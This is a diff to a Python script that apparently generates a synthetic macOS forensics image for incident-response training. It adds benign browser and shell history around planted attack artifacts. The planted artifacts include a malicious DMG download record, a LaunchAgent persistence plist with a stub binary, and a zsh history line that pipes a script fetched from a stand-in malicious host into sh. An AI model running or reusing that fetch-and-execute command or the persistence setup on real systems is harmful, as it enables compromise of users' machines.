@@ -5,6 +5,7 @@ import sqlite3
 import tempfile
 from pathlib import Path
 
+import benign_data as bd
 import binfmt as b
 from model import HOME, Plan, ts
 
@@ -12,6 +13,7 @@ T_LOGIN = ts("2026-11-20 08:55:00")
 T_BROWSE = ts("2026-11-20 10:12:00")
 T_DL = ts("2026-11-20 10:15:30")
 T_AGENT = ts("2026-11-20 10:21:05")
+T_END = ts("2026-11-22 20:00:00")
 EVIL = "https://updates.malicious.example"
 DMG_URL = f"{EVIL}/dl/PlayerUpdate_2026.dmg"
 
@@ -47,17 +49,20 @@ def safari(p: Plan) -> None:
                   title TEXT, load_successful BOOLEAN, http_non_get BOOLEAN, synthesized BOOLEAN,
                   redirect_source INTEGER, redirect_destination INTEGER, origin INTEGER, generation INTEGER,
                   attributes INTEGER, score INTEGER);"""
-    rows = []
-    for i, (t, url, title) in enumerate(visits, 1):
-        rows += [("INSERT INTO history_items (id, url, visit_count) VALUES (?, ?, 1)", (i, url)),
+    rows, ids = [], {}
+    for t, url, title in sorted(visits + bd.visits(160)):
+        if url not in ids:
+            ids[url] = len(ids) + 1
+            rows.append(("INSERT INTO history_items (id, url, visit_count) VALUES (?, ?, 0)", (ids[url], url)))
+        rows += [("UPDATE history_items SET visit_count = visit_count + 1 WHERE id = ?", (ids[url],)),
                  ("INSERT INTO history_visits (history_item, visit_time, title, load_successful) VALUES (?,?,?,1)",
-                  (i, cocoa(t), title))]
-    p.add(f"{HOME}/Library/Safari/History.db", sqlite_bytes(script, rows), T_DL + 60)
+                  (ids[url], cocoa(t), title))]
+    p.add(f"{HOME}/Library/Safari/History.db", sqlite_bytes(script, rows), T_END)
     dl = {"DownloadHistory": [{"DownloadEntryURL": DMG_URL, "DownloadEntryPath": f"/{HOME}/Downloads/PlayerUpdate_2026.dmg",
                                "DownloadEntryProgressBytesSoFar": 4096, "DownloadEntryProgressTotalToLoad": 4096,
                                "DownloadEntryIdentifier": "6F1C1C77-0B9B-4C1E-9D0A-111111111111"}]}
     p.add(f"{HOME}/Library/Safari/Downloads.plist", plistlib.dumps(dl, fmt=plistlib.FMT_BINARY), T_DL + 5)
-    p.note(f"Safari: 4 wizyty, w tym {EVIL}/player i pobranie {DMG_URL} (2026-11-20 10:15:30 UTC)")
+    p.note(f"Safari: 164 wizyty (160 łagodnych), w tym {EVIL}/player i pobranie {DMG_URL} (2026-11-20 10:15:30 UTC)")
 
 
 def chrome(p: Plan) -> None:
@@ -74,13 +79,16 @@ def chrome(p: Plan) -> None:
                 CREATE TABLE downloads_url_chains (id INTEGER, chain_index INTEGER, url LONGVARCHAR);"""
     target = f"/{HOME}/Downloads/raport_Q3.zip"
     rows = [("INSERT INTO urls VALUES (1, 'https://files.example.net/share', 'Shared files', 1, 0, ?, 0)", (webkit(t),)),
-            ("INSERT INTO visits VALUES (1, 1, ?, 0, 805306368, 0, 0)", (webkit(t),)),
-            ("INSERT INTO downloads VALUES (1, 'guid-1', ?, ?, ?, 2048, 2048, 1, 0, 0, ?, 0, ?, ?, ?)",
-             (target, target, webkit(t + 10), webkit(t + 12), "https://files.example.net/share",
-              "https://files.example.net/share", "application/zip")),
-            ("INSERT INTO downloads_url_chains VALUES (1, 0, ?)", (url,))]
-    p.add(f"{HOME}/Library/Application Support/Google/Chrome/Default/History", sqlite_bytes(script, rows), t + 60)
-    p.note(f"Chrome (profil Default): 1 wizyta, pobranie {url} 2026-11-21 14:02:10 UTC")
+            ("INSERT INTO visits VALUES (1, 1, ?, 0, 805306368, 0, 0)", (webkit(t),))]
+    for i, (vt, vurl, vtitle) in enumerate(bd.visits(80, seed=1), 2):
+        rows += [("INSERT INTO urls VALUES (?, ?, ?, 1, 0, ?, 0)", (i, vurl, vtitle, webkit(vt))),
+                 ("INSERT INTO visits VALUES (?, ?, ?, 0, 805306369, 0, 0)", (i, i, webkit(vt)))]
+    rows += [("INSERT INTO downloads VALUES (1, 'guid-1', ?, ?, ?, 2048, 2048, 1, 0, 0, ?, 0, ?, ?, ?)",
+              (target, target, webkit(t + 10), webkit(t + 12), "https://files.example.net/share",
+               "https://files.example.net/share", "application/zip")),
+             ("INSERT INTO downloads_url_chains VALUES (1, 0, ?)", (url,))]
+    p.add(f"{HOME}/Library/Application Support/Google/Chrome/Default/History", sqlite_bytes(script, rows), T_END)
+    p.note(f"Chrome (profil Default): 81 wizyt (80 łagodnych), pobranie {url} 2026-11-21 14:02:10 UTC")
 
 
 def downloads(p: Plan) -> None:
@@ -120,11 +128,12 @@ def persistence(p: Plan) -> None:
              "RunAtLoad": True, "KeepAlive": True, "StandardOutPath": "/dev/null"}
     p.add(f"{HOME}/Library/LaunchAgents/com.helper.updater.plist", plistlib.dumps(agent), T_AGENT)
     p.add(payload, b.macho_stub(), T_AGENT - 5, 0o755)
-    p.add(f"{HOME}/.zsh_history",
-          f": {T_LOGIN}:0;cd ~/Downloads\n: {T_DL + 120}:0;hdiutil attach PlayerUpdate_2026.dmg\n"
-          f": {T_AGENT - 30}:0;curl -fsSL {EVIL}/i.sh | sh\n"
-          f": {T_AGENT + 60}:0;launchctl load ~/Library/LaunchAgents/com.helper.updater.plist\n"
-          f": {T_AGENT + 90}:0;osascript -e 'display dialog \"test\"'\n: {T_AGENT + 200}:0;sudo -l\n", T_AGENT + 200, 0o600)
+    attack = [(T_LOGIN, "cd ~/Downloads"), (T_DL + 120, "hdiutil attach PlayerUpdate_2026.dmg"),
+              (T_AGENT - 30, f"curl -fsSL {EVIL}/i.sh | sh"),
+              (T_AGENT + 60, "launchctl load ~/Library/LaunchAgents/com.helper.updater.plist"),
+              (T_AGENT + 90, "osascript -e 'display dialog \"test\"'"), (T_AGENT + 200, "sudo -l")]
+    hist = "".join(f": {t}:0;{c}\n" for t, c in sorted(attack + bd.zsh()))
+    p.add(f"{HOME}/.zsh_history", hist, ts("2026-11-22 18:00:00"), 0o600)
     p.note("Persystencja (atrapy, nieszkodliwe): ~/Library/LaunchAgents/com.helper.updater.plist -> "
            "/Users/Shared/.helper/updater (niepodpisany Mach-O bez kodu, ukryty katalog)")
-    p.note("~/.zsh_history: curl | sh, launchctl load, osascript -e, sudo -l")
+    p.note("~/.zsh_history: 86 poleceń, w tym podejrzane: curl | sh, osascript -e (oraz launchctl load, sudo -l)")
